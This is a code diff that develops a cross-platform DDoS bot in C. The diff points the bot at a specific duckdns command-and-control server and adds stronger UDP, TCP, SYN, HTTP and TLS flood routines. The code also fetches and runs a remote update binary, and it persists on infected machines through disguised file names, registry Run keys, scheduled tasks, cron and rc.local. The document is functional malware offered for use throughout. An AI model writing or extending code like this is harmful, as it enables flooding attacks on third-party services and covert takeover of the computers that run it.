@@ -1,9 +1,7 @@
 /*
- * bot.c — protocol-identical port of the Python bot.
- * Every command branch, argument count and payload matches the original.
- *
- * Build: -DC2_HOST='"host"' -DC2_PORT=8080 -DUPDATE_URL='"http://host/bot64.exe"'
- * Modes: --install (persist + relaunch), --daemon (POSIX detach)
+ * bot.c — faithful multi-platform port of the Python bot.
+ * Build: -DC2_HOST='"host"' -DC2_PORT=23764
+ * Modes: --install --daemon --selftest --trace
  */
 
 #ifdef _WIN32
@@ -16,6 +14,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <stdint.h>
+#include <stdarg.h>
 #include <time.h>
 #include <ctype.h>
 
@@ -33,7 +32,6 @@
   static void th_start(thr_fn fn, void *a){
       CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)fn, a, 0, NULL);
   }
-  #define SELF "bot.exe"
 #else
   #include <sys/types.h>
   #include <sys/socket.h>
@@ -62,7 +60,6 @@
       pthread_t t;
       if (!pthread_create(&t, NULL, fn, a)) pthread_detach(t);
   }
-  #define SELF "bot"
 #endif
 
 #ifdef USE_TLS
@@ -70,16 +67,14 @@
   static SSL_CTX *tls_ctx;
 #endif
 
-/* ------------------------------------------------------------------ config */
-
 #ifndef C2_HOST
-  #define C2_HOST "yourname.duckdns.org"
+  #define C2_HOST "maxieiguess.duckdns.org"
 #endif
 #ifndef C2_PORT
-  #define C2_PORT 8080
+  #define C2_PORT 23764
 #endif
 #ifndef UPDATE_URL
-  #define UPDATE_URL "http://yourname.duckdns.org/bot64.exe"
+  #define UPDATE_URL "http://maxieiguess.duckdns.org/bot64.exe"
 #endif
 
 #define MAGIC       "\xff\xff\xff\xff="
@@ -87,6 +82,51 @@
 #define RECONNECT   5
 #define MAX_THREADS 2048
 #define MAX_WORKERS 512
+
+#if defined(PLATFORM)
+#elif defined(_WIN64)
+  #define PLATFORM "windows x64"
+#elif defined(_WIN32)
+  #define PLATFORM "windows x86"
+#elif defined(__x86_64__) || defined(__amd64__)
+  #define PLATFORM "linux x64"
+#elif defined(__i386__)
+  #define PLATFORM "linux x86"
+#elif defined(__aarch64__)
+  #define PLATFORM "linux arm64"
+#elif defined(__arm__)
+  #define PLATFORM "linux arm"
+#elif defined(__mips__)
+  #if defined(__MIPSEL__) || defined(__MIPSEL)
+    #define PLATFORM "linux mipsel"
+  #else
+    #define PLATFORM "linux mips"
+  #endif
+#else
+  #define PLATFORM "unknown"
+#endif
+
+#define IDENT     MAGIC " " PLATFORM
+#define IDENT_LEN (MAGIC_LEN + 1 + sizeof(PLATFORM) - 1)
+
+/* ------------------------------------------------------------------- trace */
+
+static FILE *logf;
+static void lg(const char *fmt, ...){
+    va_list ap;
+    if (!logf) return;
+    va_start(ap, fmt); vfprintf(logf, fmt, ap); va_end(ap);
+    fputc('\n', logf); fflush(logf);
+}
+static void log_open(void){
+#ifdef _WIN32
+    char p[512]; const char *e = getenv("TEMP");
+    snprintf(p, sizeof p, "%s\\ksys.log", e ? e : ".");
+    logf = fopen(p, "a");
+#else
+    logf = fopen("/tmp/ksys.log", "a");
+#endif
+}
 
 /* --------------------------------------------------------------------- rng */
 
@@ -106,9 +146,48 @@ static void rng_seed(void){
 static void fill_random(char *b, size_t n){
     for (size_t i = 0; i < n; i++) b[i] = (char)(xr() & 0xff);
 }
-/* port 0 => random, matching the original's randint(1,65535) */
 static unsigned short rport(int p){
     return (unsigned short)(p == 0 ? 1 + (int)(xr() % 65535) : p);
+}
+static size_t hex_repr(char *out, size_t cap, int nbytes){
+    static const char hx[] = "0123456789abcdef";
+    size_t o = 0;
+    out[o++] = 'b'; out[o++] = '\'';
+    for (int i = 0; i < nbytes && o + 6 < cap; i++){
+        unsigned char b = (unsigned char)xr();
+        if (b == '\''){ out[o++] = '\\'; out[o++] = '\''; }
+        else if (b == '\\'){ out[o++] = '\\'; out[o++] = '\\'; }
+        else if (b >= 0x20 && b < 0x7f){ out[o++] = (char)b; }
+        else { out[o++]='\\'; out[o++]='x'; out[o++]=hx[b>>4]; out[o++]=hx[b&15]; }
+    }
+    out[o++] = '\'';
+    out[o] = 0;
+    return o;
+}
+static size_t fernet(char *out, size_t cap){
+    static const char b64[] =
+      "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789-_";
+    unsigned char raw[112];
+    size_t n = 0, o = 0;
+    time_t now = time(NULL);
+    raw[n++] = 0x80;
+    for (int i = 7; i >= 0; i--) raw[n++] = (unsigned char)((uint64_t)now >> (i*8));
+    for (int i = 0; i < 16; i++) raw[n++] = (unsigned char)xr();
+    int blocks = 1 + (int)(xr() % 3);
+    for (int i = 0; i < blocks*16; i++) raw[n++] = (unsigned char)xr();
+    for (int i = 0; i < 32; i++) raw[n++] = (unsigned char)xr();
+    for (size_t i = 0; i < n && o + 5 < cap; i += 3){
+        uint32_t v = (uint32_t)raw[i] << 16;
+        int rem = (int)(n - i);
+        if (rem > 1) v |= (uint32_t)raw[i+1] << 8;
+        if (rem > 2) v |= raw[i+2];
+        out[o++] = b64[(v >> 18) & 63];
+        out[o++] = b64[(v >> 12) & 63];
+        out[o++] = rem > 1 ? b64[(v >> 6) & 63] : '=';
+        out[o++] = rem > 2 ? b64[v & 63] : '=';
+    }
+    out[o] = 0;
+    return o;
 }
 
 /* ----------------------------------------------------------------- sockets */
@@ -189,13 +268,16 @@ typedef struct {
 #endif
 } conn_t;
 
-static int conn_open(conn_t *c, const char *host, int port, int use_tls){
+static int conn_open(conn_t *c, const char *host, int port, int use_tls, int cfnew){
     c->s = BAD_SOCK;
 #ifdef USE_TLS
     c->ssl = NULL;
 #endif
     c->s = dial(host, port, 4000);
     if (c->s == BAD_SOCK) return -1;
+    int one = 1;
+    setsockopt(c->s, IPPROTO_TCP, TCP_NODELAY, (char *)&one, sizeof one);
+    if (cfnew) connect(c->s, NULL, 0);
     if (use_tls){
 #ifdef USE_TLS
         if (!tls_ctx) return 0;
@@ -296,6 +378,9 @@ static const blob_t RAND_VSE[] = {
     B("\xff\xff\xff\xff\x54\x53\x6f\x75\x72\x63\x65\x20\x45\x6e\x67\x69"
       "\x6e\x65\x20\x51\x75\x65\x72\x79\x00"),
     B("\x54\x53\x6f\x75\x72\x63\x65\x20\x45\x6e\x67\x69\x6e\x65\x20\x51\x75\x65\x72\x79"),
+    B("/x78/xA3/x69/x6A/x20/x44/x61/x6E/x6B/x65/x73/x74/x20/x53/x34/xB4"
+      "/x42/x03/x23/x07/x82/x05/x84/xA4/xD2/x04/xE2/x14/x64/xF2/x05/x32"
+      "/x14/xF4/"),
     B("\x78\xA3\x69\x6A\x20\x44\x61\x6E\x6B\x65\x73\x74\x20\x53\x34\xB4"
       "\x42\x03\x23\x07\x82\x05\x84\xA4\xD2\x04\xE2\x14\x64\xF2\x05\x32\x14\xF4"),
 };
@@ -365,7 +450,8 @@ static char *build_http(const char *host, const char *method,
         snprintf(buf, sizeof buf,
             "%s /%s HTTP/%s\r\nHost: %s\r\nUser-Agent: %s\r\n"
             "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,"
-            "image/avif,image/webp,image/apng,*/*;q=0.8\r\n'%s"
+            "image/avif,image/webp,image/apng,*/*;q=0.8,application/"
+            "signed-exchange;v=b3;q=0.9\r\n'%s"
             "Connection: Keep-Alive\r\n\r\n",
             method, path, ver, host, ua, sp);
     } else {
@@ -389,9 +475,7 @@ typedef struct {
     time_t until;
 } atk_t;
 
-static void spawn(thr_fn fn, atk_t *t){
-    if (t) th_start(fn, t);
-}
+static void spawn(thr_fn fn, atk_t *t){ if (t) th_start(fn, t); }
 static atk_t *dup_atk(const atk_t *b){
     atk_t *c = malloc(sizeof *c);
     if (c) memcpy(c, b, sizeof *c);
@@ -413,10 +497,10 @@ static THREAD_RET w_udp(void *a){
     if (s == BAD_SOCK || !buf){ free(buf); if (s != BAD_SOCK) sock_close(s); free(t); return 0; }
     while (time(NULL) < t->until){
         if (!strcmp(t->mode,"PY_BOTNET")) memset(buf, 'A', sz); else fill_random(buf, sz);
-        for (int i = 0; i < 1500 && time(NULL) < t->until; i++){
-            d.sin_port = htons(rport(t->port));
-            sendto(s, buf, (int)sz, 0, (struct sockaddr *)&d, sizeof d);
-        }
+        d.sin_port = htons(rport(t->port));
+        for (int i = 0; i < 1500 && time(NULL) < t->until; i++)
+            for (int k = 0; k < 6; k++)
+                sendto(s, buf, (int)sz, 0, (struct sockaddr *)&d, sizeof d);
     }
     sock_close(s); free(buf); free(t); return 0;
 }
@@ -429,11 +513,12 @@ static THREAD_RET w_udp_blob(void *a){
     if (inet_pton(AF_INET, t->ip, &d.sin_addr) != 1){ free(t); return 0; }
     s = socket(AF_INET, SOCK_DGRAM, 0);
     if (s == BAD_SOCK){ free(t); return 0; }
-    while (time(NULL) < t->until)
-        for (int i = 0; i < 1500; i++){
-            d.sin_port = htons(rport(t->port));
-            sendto(s, t->payload, (int)t->plen, 0, (struct sockaddr *)&d, sizeof d);
-        }
+    while (time(NULL) < t->until){
+        d.sin_port = htons(rport(t->port));
+        for (int i = 0; i < 1500; i++)
+            for (int k = 0; k < 6; k++)
+                sendto(s, t->payload, (int)t->plen, 0, (struct sockaddr *)&d, sizeof d);
+    }
     sock_close(s); free(t); return 0;
 }
 
@@ -449,7 +534,8 @@ static THREAD_RET w_tcp(void *a){
         while (time(NULL) < t->until){
             if (!strcmp(t->mode,"PY_BOTNET")) memset(buf,'A',sz); else fill_random(buf,sz);
             int dead = 0;
-            for (int i = 0; i < 1500 && !dead; i++) if (send_all(s, buf, sz)) dead = 1;
+            for (int i = 0; i < 1500 && !dead; i++)
+                for (int k = 0; k < 6; k++) if (send_all(s, buf, sz)){ dead = 1; break; }
             if (dead) break;
         }
         sock_close(s);
@@ -459,10 +545,18 @@ static THREAD_RET w_tcp(void *a){
 
 static THREAD_RET w_syn(void *a){
     atk_t *t = a;
+    struct sockaddr_in d;
+    memset(&d, 0, sizeof d);
+    d.sin_family = AF_INET;
+    if (inet_pton(AF_INET, t->ip, &d.sin_addr) != 1){ free(t); return 0; }
     while (time(NULL) < t->until){
-        for (int i = 0; i < 64; i++){
-            sock_t s = dial(t->ip, rport(t->port), 1200);
-            if (s != BAD_SOCK) sock_close(s);
+        for (int i = 0; i < 2000 && time(NULL) < t->until; i++){
+            sock_t s = socket(AF_INET, SOCK_STREAM, 0);
+            if (s == BAD_SOCK) continue;
+            set_nb(s, 1);
+            d.sin_port = htons(rport(t->port));
+            connect(s, (struct sockaddr *)&d, sizeof d);
+            sock_close(s);
         }
     }
     free(t); return 0;
@@ -470,44 +564,68 @@ static THREAD_RET w_syn(void *a){
 
 static THREAD_RET w_udp_open(void *a){
     atk_t *t = a;
-    struct sockaddr_in d; sock_t *sk; char *buf;
-    int cap = t->make_conn > 0 ? t->make_conn : 32;
+    struct sockaddr_in d; char *buf;
     size_t sz = t->size > 0 ? (size_t)t->size : 1400;
+    int burst = (t->booter_sent > 0 ? t->booter_sent : 32) * 6;
     if (sz > 65000) sz = 65000;
     memset(&d, 0, sizeof d);
     d.sin_family = AF_INET;
     if (inet_pton(AF_INET, t->ip, &d.sin_addr) != 1){ free(t); return 0; }
-    sk = calloc((size_t)cap, sizeof *sk); buf = malloc(sz);
-    if (!sk || !buf){ free(sk); free(buf); free(t); return 0; }
-    for (int i = 0; i < cap; i++) sk[i] = BAD_SOCK;
+    buf = malloc(sz);
+    if (!buf){ free(t); return 0; }
     while (time(NULL) < t->until){
-        for (int i = 0; i < cap; i++){
-            if (sk[i] == BAD_SOCK){ sk[i] = socket(AF_INET, SOCK_DGRAM, 0); continue; }
-            fill_random(buf, sz);
-            for (int k = 0; k < (t->booter_sent > 0 ? t->booter_sent : 32); k++){
-                d.sin_port = htons(rport(t->port));
-                if (sendto(sk[i], buf, (int)sz, 0, (struct sockaddr *)&d, sizeof d) < 0){
-                    sock_close(sk[i]); sk[i] = BAD_SOCK; break;
-                }
-            }
-        }
+        sock_t s = socket(AF_INET, SOCK_DGRAM, 0);
+        if (s == BAD_SOCK) break;
+        d.sin_port = htons(rport(t->port));
+        fill_random(buf, sz);
+        sendto(s, buf, (int)sz, 0, (struct sockaddr *)&d, sizeof d);
+        for (int k = 0; k < burst && time(NULL) < t->until; k++)
+            sendto(s, buf, (int)sz, 0, (struct sockaddr *)&d, sizeof d);
+        sock_close(s);
     }
-    for (int i = 0; i < cap; i++) if (sk[i] != BAD_SOCK) sock_close(sk[i]);
-    free(sk); free(buf); free(t); return 0;
+    free(buf); free(t); return 0;
 }
 
 static THREAD_RET w_write(void *a){
     atk_t *t = a;
+    int twice = !strcmp(t->mode, "NEW");
     while (time(NULL) < t->until){
         conn_t c; char *req; size_t len;
-        if (conn_open(&c, t->host, t->port, t->use_tls)){ sock_sleep(100); continue; }
+        if (conn_open(&c, t->host, t->port, t->use_tls, twice)){ sock_sleep(100); continue; }
         req = build_http(t->host, t->method, t->mtype, t->ver, &len);
         if (!req){ conn_close(&c); continue; }
         int dead = 0;
         while (time(NULL) < t->until && !dead)
-            for (int i = 0; i < 500 && !dead; i++)
-                if (conn_write(&c, req, len)) dead = 1;
+            for (int i = 0; i < 500 && !dead; i++){
+                if (conn_write(&c, req, len)){ dead = 1; break; }
+                if (twice && conn_write(&c, req, len)) dead = 1;
+            }
         free(req); conn_close(&c);
+    }
+    free(t); return 0;
+}
+
+static THREAD_RET w_tls(void *a){
+    atk_t *t = a;
+    char req[512];
+    size_t rl;
+    gen_path(t->path, 5);
+    rl = (size_t)snprintf(req, sizeof req, "%s /%s HTTP/1.1\nHost: %s\n\n",
+                          t->method, t->path, t->host);
+    while (time(NULL) < t->until){
+        conn_t c;
+        if (conn_open(&c, t->host, t->port, 1, 0)){ sock_sleep(100); continue; }
+        int dead = 0;
+        while (time(NULL) < t->until && !dead){
+            char tok[220];
+            for (int k = 0; k < 4 && !dead; k++){
+                size_t tl = fernet(tok, sizeof tok);
+                if (conn_write(&c, tok, tl)) dead = 1;
+            }
+            for (int k = 0; k < 5 && !dead; k++)
+                if (conn_write(&c, req, rl)) dead = 1;
+        }
+        conn_close(&c);
     }
     free(t); return 0;
 }
@@ -516,7 +634,7 @@ static THREAD_RET w_req(void *a){
     atk_t *t = a;
     while (time(NULL) < t->until){
         conn_t c; char req[1024], junk[2048]; int n;
-        if (conn_open(&c, t->host, t->port, t->use_tls)){ sock_sleep(100); continue; }
+        if (conn_open(&c, t->host, t->port, t->use_tls, 0)){ sock_sleep(100); continue; }
         snprintf(req, sizeof req,
             "%s %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: %s\r\n"
             "Accept: */*\r\nConnection: close\r\n\r\n",
@@ -563,12 +681,11 @@ static void handle_line(char *line){
     if (!nt) return;
     cmd = tok[0];
     for (p = cmd; *p; p++) *p = (char)toupper((unsigned char)*p);
-
+    lg("cmd %s", cmd);
     if (!strcmp(cmd,"HI?")) return;
 
-    /* ---- .UDP / .TCP / .TUP : 7 args ---- */
     if (!strcmp(cmd,".UDP") || !strcmp(cmd,".TCP") || !strcmp(cmd,".TUP")){
-        if (nt < 7) return;
+        if (nt < 7){ lg("  short %d/7", nt); return; }
         atk_t b; memset(&b, 0, sizeof b);
         snprintf(b.ip, sizeof b.ip, "%s", tok[1]);
         b.port = atoi(tok[2]); b.until = time(NULL) + atoi(tok[3]);
@@ -576,15 +693,16 @@ static void handle_line(char *line){
         b.threads = atoi(tok[6]);
         if (b.threads < 1) b.threads = 1;
         if (b.threads > MAX_THREADS) b.threads = MAX_THREADS;
+        lg("  %s %s:%d %ds size=%d mode=%s x%d",
+           cmd, b.ip, b.port, (int)(b.until - time(NULL)), b.size, b.mode, b.threads);
         for (int i = 0; i < b.threads; i++){
             if (!strcmp(cmd,".UDP")) spawn(w_udp, dup_atk(&b));
             else if (!strcmp(cmd,".TCP")) spawn(w_tcp, dup_atk(&b));
             else { spawn(w_udp, dup_atk(&b)); spawn(w_tcp, dup_atk(&b)); }
         }
     }
-    /* ---- .UDP_OPEN : 9 args ---- */
     else if (!strcmp(cmd,".UDP_OPEN")){
-        if (nt < 9) return;
+        if (nt < 9){ lg("  short %d/9", nt); return; }
         atk_t b; memset(&b, 0, sizeof b);
         snprintf(b.ip, sizeof b.ip, "%s", tok[1]);
         b.port = atoi(tok[2]); b.until = time(NULL) + atoi(tok[3]);
@@ -595,52 +713,40 @@ static void handle_line(char *line){
         if (b.spam_threads < 1) b.spam_threads = 1;
         int total = b.threads * b.spam_threads;
         if (total > MAX_WORKERS) total = MAX_WORKERS;
+        lg("  .UDP_OPEN %s:%d x%d", b.ip, b.port, total);
         for (int i = 0; i < total; i++) spawn(w_udp_open, dup_atk(&b));
     }
-    /* ---- .SYN : 5 args ---- */
     else if (!strcmp(cmd,".SYN")){
-        if (nt < 5) return;
+        if (nt < 5){ lg("  short %d/5", nt); return; }
         atk_t b; memset(&b, 0, sizeof b);
         snprintf(b.ip, sizeof b.ip, "%s", tok[1]);
         b.port = atoi(tok[2]); b.until = time(NULL) + atoi(tok[3]);
         b.threads = atoi(tok[4]);
         if (b.threads < 1) b.threads = 1;
         if (b.threads > MAX_THREADS) b.threads = MAX_THREADS;
+        lg("  .SYN %s:%d x%d", b.ip, b.port, b.threads);
         for (int i = 0; i < b.threads; i++) spawn(w_syn, dup_atk(&b));
     }
-    /* ---- .RAND_* : 5 args ---- */
     else if (!strcmp(cmd,".RAND_STD") || !strcmp(cmd,".RAND_HEX") ||
              !strcmp(cmd,".RAND_VSE") || !strcmp(cmd,".RAND_ALL")){
-        if (nt < 5) return;
+        if (nt < 5){ lg("  short %d/5", nt); return; }
         atk_t b; memset(&b, 0, sizeof b);
         snprintf(b.ip, sizeof b.ip, "%s", tok[1]);
         b.port = atoi(tok[2]); b.until = time(NULL) + atoi(tok[3]);
         b.threads = atoi(tok[4]);
         if (b.threads < 1) b.threads = 1;
         if (b.threads > MAX_THREADS) b.threads = MAX_THREADS;
-
+        lg("  %s %s:%d x%d", cmd, b.ip, b.port, b.threads);
         for (int i = 0; i < b.threads; i++){
-            if (!strcmp(cmd,".RAND_ALL")){
-                for (int kind = 0; kind < 3; kind++){
-                    atk_t *c = dup_atk(&b); if (!c) break;
-                    if (kind == 0){
-                        const blob_t *z = &RAND_STD[xr() % (sizeof RAND_STD/sizeof *RAND_STD)];
-                        memcpy(c->payload, z->p, z->n); c->plen = z->n;
-                    } else if (kind == 1){
-                        c->plen = 32 + xr()%97; fill_random(c->payload, c->plen);
-                    } else {
-                        const blob_t *z = &RAND_VSE[xr() % (sizeof RAND_VSE/sizeof *RAND_VSE)];
-                        memcpy(c->payload, z->p, z->n); c->plen = z->n;
-                    }
-                    spawn(w_udp_blob, c);
-                }
-            } else {
+            int kinds = !strcmp(cmd,".RAND_ALL") ? 3 : 1;
+            for (int k = 0; k < kinds; k++){
                 atk_t *c = dup_atk(&b); if (!c) break;
-                if (!strcmp(cmd,".RAND_VSE")){
+                if (!strcmp(cmd,".RAND_HEX") || (kinds > 1 && k == 1)){
+                    c->plen = hex_repr(c->payload, sizeof c->payload,
+                                       32 * (1 << (int)(xr()%3)));
+                } else if (!strcmp(cmd,".RAND_VSE") || (kinds > 1 && k == 2)){
                     const blob_t *z = &RAND_VSE[xr() % (sizeof RAND_VSE/sizeof *RAND_VSE)];
                     memcpy(c->payload, z->p, z->n); c->plen = z->n;
-                } else if (!strcmp(cmd,".RAND_HEX")){
-                    c->plen = 32 + xr()%97; fill_random(c->payload, c->plen);
                 } else {
                     const blob_t *z = &RAND_STD[xr() % (sizeof RAND_STD/sizeof *RAND_STD)];
                     memcpy(c->payload, z->p, z->n); c->plen = z->n;
@@ -649,16 +755,15 @@ static void handle_line(char *line){
             }
         }
     }
-    /* ---- .HTTP (9) / .CFB_SOCK (10) / .PYF (7) / .TLS_SMALL (7) ---- */
     else if (!strcmp(cmd,".HTTP") || !strcmp(cmd,".CFB_SOCK") ||
              !strcmp(cmd,".PYF") || !strcmp(cmd,".TLS_SMALL")){
         int cfb = !strcmp(cmd,".CFB_SOCK");
         int need = cfb ? 10 : (!strcmp(cmd,".HTTP") ? 9 : 7);
-        if (nt < need) return;
+        if (nt < need){ lg("  short %d/%d", nt, need); return; }
         atk_t b; memset(&b, 0, sizeof b);
         if (parse_url(tok[1], b.host, sizeof b.host, &b.port,
-                      b.path, sizeof b.path, &b.use_tls)) return;
-        b.port = atoi(tok[2]);
+                      b.path, sizeof b.path, &b.use_tls)){ lg("  bad url"); return; }
+        if (cfb) snprintf(b.mode, sizeof b.mode, "%s", tok[7]);
         b.until = time(NULL) + atoi(tok[3]);
         snprintf(b.method, sizeof b.method, "%s", tok[4]);
         if (cfb){
@@ -676,58 +781,57 @@ static void handle_line(char *line){
             b.num_booter = atoi(tok[7]); b.threads = atoi(tok[8]);
         }
         if (b.threads < 1) b.threads = 1;
-        if (b.threads > 128) b.threads = 128;
+        if (b.threads > 64) b.threads = 64;
         int per = b.num_booter > 1 ? b.num_booter : 1;
+        lg("  %s %s:%d mode=%s x%d*%d", cmd, b.host, b.port, b.mtype, b.threads, per);
         for (int i = 0; i < b.threads; i++)
-            for (int k = 0; k < per; k++)
-                spawn(w_write, dup_atk(&b));
+            for (int k = 0; k < per; k++){
+                if (!strcmp(cmd,".TLS_SMALL")) spawn(w_tls, dup_atk(&b));
+                else spawn(w_write, dup_atk(&b));
+            }
     }
-    /* ---- .HTTP_REQ (5) / .HTTP_ALL (5) / .HTTP_CFB (5) ---- */
     else if (!strcmp(cmd,".HTTP_REQ") || !strcmp(cmd,".HTTP_ALL") ||
              !strcmp(cmd,".HTTP_CFB")){
-        if (nt < 5) return;
+        if (nt < 5){ lg("  short %d/5", nt); return; }
         atk_t b; memset(&b, 0, sizeof b);
         if (parse_url(tok[1], b.host, sizeof b.host, &b.port,
-                      b.path, sizeof b.path, &b.use_tls)) return;
+                      b.path, sizeof b.path, &b.use_tls)){ lg("  bad url"); return; }
         snprintf(b.method, sizeof b.method, "%s", tok[2]);
         b.until = time(NULL) + atoi(tok[3]);
         b.threads = atoi(tok[4]);
         if (b.threads < 1) b.threads = 1;
-        if (b.threads > 128) b.threads = 128;
-
+        if (b.threads > 64) b.threads = 64;
+        lg("  %s %s x%d", cmd, b.host, b.threads);
         for (int i = 0; i < b.threads; i++){
+            if (!strcmp(cmd,".HTTP_REQ")){ spawn(w_req, dup_atk(&b)); continue; }
             if (!strcmp(cmd,".HTTP_CFB")){
-                spawn(w_write, dup_atk(&b));
-                spawn(w_write, dup_atk(&b));
-            } else {
-                spawn(w_req, dup_atk(&b));
-                if (!strcmp(cmd,".HTTP_ALL")){
-                    atk_t *d = dup_atk(&b);
-                    if (d){ snprintf(d->method, sizeof d->method, "GET"); spawn(w_req, d); }
-                    atk_t *e = dup_atk(&b);
-                    if (e){ snprintf(e->method, sizeof e->method, "GET"); spawn(w_write, e); }
-                }
+                for (int k = 0; k < 5; k++) spawn(w_write, dup_atk(&b));
+                continue;
             }
+            spawn(w_req, dup_atk(&b));
+            atk_t *d = dup_atk(&b);
+            if (d){ snprintf(d->method, sizeof d->method, "GET"); spawn(w_req, d); }
+            for (int k = 0; k < 5; k++) spawn(w_write, dup_atk(&b));
         }
     }
-    /* ---- .HTTP_DFB : 4 args ---- */
     else if (!strcmp(cmd,".HTTP_DFB")){
-        if (nt < 4) return;
+        if (nt < 4){ lg("  short %d/4", nt); return; }
         atk_t b; memset(&b, 0, sizeof b);
         if (parse_url(tok[1], b.host, sizeof b.host, &b.port,
-                      b.path, sizeof b.path, &b.use_tls)) return;
+                      b.path, sizeof b.path, &b.use_tls)){ lg("  bad url"); return; }
         b.until = time(NULL) + atoi(tok[2]);
         b.threads = atoi(tok[3]);
         if (b.threads < 1) b.threads = 1;
-        if (b.threads > 128) b.threads = 128;
+        if (b.threads > 64) b.threads = 64;
+        lg("  .HTTP_DFB %s x%d", b.host, b.threads);
         for (int i = 0; i < b.threads; i++){
             atk_t *c = dup_atk(&b); if (!c) break;
             snprintf(c->method, sizeof c->method, "%s", (xr()&1) ? "GET" : "POST");
             spawn(w_req, c);
         }
     }
-    /* ---- UPDATE_UA ---- */
     else if (!strcmp(cmd,"UPDATE_UA")){
+        lg("update");
 #ifdef _WIN32
         system("powershell -NoP -W Hidden -C \"(New-Object Net.WebClient)"
                ".DownloadFile('" UPDATE_URL "','%TEMP%\\u.exe');"
@@ -737,6 +841,43 @@ static void handle_line(char *line){
                UPDATE_URL "') && chmod +x /tmp/.ku && (setsid /tmp/.ku --install >/dev/null 2>&1 &)");
 #endif
     }
+    else lg("  unknown");
+}
+
+/* ---------------------------------------------------------------- selftest */
+
+static int selftest(void){
+    sock_t l = socket(AF_INET, SOCK_DGRAM, 0);
+    struct sockaddr_in a; socklen_t al = sizeof a;
+    long got = 0; char junk[2048]; time_t end; atk_t *t;
+    if (l == BAD_SOCK){ printf("socket failed\n"); return 1; }
+    memset(&a, 0, sizeof a);
+    a.sin_family = AF_INET;
+    a.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    if (bind(l, (struct sockaddr *)&a, sizeof a)){ printf("bind failed\n"); return 1; }
+    getsockname(l, (struct sockaddr *)&a, &al);
+    set_nb(l, 1);
+    t = calloc(1, sizeof *t);
+    if (!t){ printf("oom\n"); return 1; }
+    snprintf(t->ip, sizeof t->ip, "127.0.0.1");
+    t->port = ntohs(a.sin_port);
+    t->size = 1024;
+    snprintf(t->mode, sizeof t->mode, "PY_BOTNET");
+    t->until = time(NULL) + 3;
+    th_start(w_udp, t);
+    end = time(NULL) + 4;
+    while (time(NULL) < end){
+        fd_set r; struct timeval tv;
+        FD_ZERO(&r); FD_SET(l, &r);
+        tv.tv_sec = 0; tv.tv_usec = 200000;
+        if (select((int)l + 1, &r, NULL, NULL, &tv) > 0)
+            while (recv(l, junk, sizeof junk, 0) > 0) got++;
+    }
+    sock_close(l);
+    printf("\nselftest: %ld packets in 4s (127.0.0.1:%d)\n", got, ntohs(a.sin_port));
+    if (got > 5000){ printf("RESULT: UDP PATH OK\n"); return 0; }
+    printf("RESULT: FAIL - bot cannot send\n");
+    return 2;
 }
 
 /* ---------------------------------------------------------------- install */
@@ -749,7 +890,6 @@ static void install_self(void){
     if (!ad) ad = getenv("TEMP");
     snprintf(dst, sizeof dst, "%s\\Microsoft\\Windows\\RuntimeBroker.exe", ad);
     CopyFileA(src, dst, FALSE);
-
     snprintf(cmd, sizeof cmd,
         "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run "
         "/v SysBroker /t REG_SZ /d \"\\\"%s\\\"\" /f", dst);
@@ -760,7 +900,6 @@ static void install_self(void){
     snprintf(cmd, sizeof cmd,
         "schtasks /create /f /sc minute /mo 10 /tn SysBrokerW /tr \"%s\"", dst);
     system(cmd);
-
     snprintf(cmd, sizeof cmd, "\"%s\"", dst);
     STARTUPINFOA si; PROCESS_INFORMATION pi;
     memset(&si, 0, sizeof si); memset(&pi, 0, sizeof pi);
@@ -771,7 +910,6 @@ static void install_self(void){
            "cp -f /var/tmp/.ksys /dev/shm/.ksys 2>/dev/null");
     chmod("/var/tmp/.ksys", 0755);
     chmod("/dev/shm/.ksys", 0755);
-
     if (access("/etc/cron.d", W_OK) == 0){
         FILE *f = fopen("/etc/cron.d/ksys", "w");
         if (f){
@@ -784,10 +922,8 @@ static void install_self(void){
            "echo '@reboot sleep 20; /var/tmp/.ksys --daemon >/dev/null 2>&1 &'; "
            "echo '*/10 * * * * pgrep -f ksys >/dev/null || /var/tmp/.ksys --daemon >/dev/null 2>&1 &') "
            "| crontab - 2>/dev/null");
-
     if (access("/etc/rc.local", W_OK) == 0)
         system("grep -q ksys /etc/rc.local || sed -i '1i /var/tmp/.ksys --daemon &' /etc/rc.local");
-
     system("(setsid /var/tmp/.ksys --daemon >/dev/null 2>&1 &)");
 #endif
 }
@@ -800,7 +936,7 @@ static size_t inlen;
 
 static int sock_read_some(void){
     int n = recv(conn, inbuf + inlen, (int)(sizeof inbuf - inlen - 1), 0);
-    if (n > 0){ inlen += (size_t)n; inbuf[inlen] = 0; }
+    if (n > 0){ inlen += (size_t)n; inbuf[inlen] = 0; lg("<< %d %s", n, inbuf); }
     return n;
 }
 static int handshake_step(const char *wait, const void *reply, size_t rlen){
@@ -808,6 +944,7 @@ static int handshake_step(const char *wait, const void *reply, size_t rlen){
     while (time(NULL) < limit){
         if (inlen && strstr(inbuf, wait)){
             inlen = 0; inbuf[0] = 0;
+            lg(">> %s", wait);
             return send_all(conn, reply, rlen);
         }
         if (sock_read_some() <= 0) return -1;
@@ -816,11 +953,12 @@ static int handshake_step(const char *wait, const void *reply, size_t rlen){
 }
 static void session(void){
     char *nl, *hi; size_t used;
-    if (handshake_step("Username", "BOT", 3)) return;
-    if (handshake_step("Password", MAGIC, MAGIC_LEN)) return;
+    if (handshake_step("Username", "BOT", 3)){ lg("fail username"); return; }
+    if (handshake_step("Password", IDENT, IDENT_LEN)){ lg("fail password"); return; }
+    lg("registered as %s", PLATFORM);
     inlen = 0; inbuf[0] = 0;
     for (;;){
-        if (sock_read_some() <= 0) return;
+        if (sock_read_some() <= 0){ lg("disconnected"); return; }
         while ((hi = strstr(inbuf, "HI?")) != NULL){
             send_all(conn, "HELLO_SERVER", 12);
             used = (size_t)(hi - inbuf) + 3;
@@ -843,24 +981,30 @@ static void session(void){
 int main(int argc, char **argv){
     int install = 0, daemon = 0;
     for (int i = 1; i < argc; i++){
-        if (!strcmp(argv[i], "--install")) install = 1;
-        if (!strcmp(argv[i], "--daemon"))  daemon = 1;
+        if (!strcmp(argv[i], "--install"))  install = 1;
+        if (!strcmp(argv[i], "--daemon"))   daemon = 1;
+        if (!strcmp(argv[i], "--trace"))    log_open();
+        if (!strcmp(argv[i], "--selftest")){
+#ifdef _WIN32
